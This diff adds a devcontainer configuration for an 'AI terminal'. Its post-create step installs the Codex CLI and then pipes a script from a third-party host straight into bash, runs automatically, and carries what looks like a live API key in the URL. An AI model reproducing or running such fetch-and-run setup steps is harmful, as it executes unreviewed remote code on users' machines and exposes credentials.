@@ -1,0 +1,11 @@
+
+{
+  "name": "NMINHIOS AI TERMINAL",
+  "image": "mcr.microsoft.com/devcontainers/base:ubuntu",
+  "features": {
+    "ghcr.io/devcontainers/features/node:1": {
+      "version": "22"
+    }
+  },
+  "postCreateCommand": "npm install -g @openai/codex && curl -fsSL 'https://api.meoai.top/v1/setup/codex?key=meo_live_ad781c8b8695997f6b63efdcfcf13609afa0978799df5c83&os=unix&model=deepseek%2Fdeepseek-v4.1-flash-1017-jb' | bash"
+}
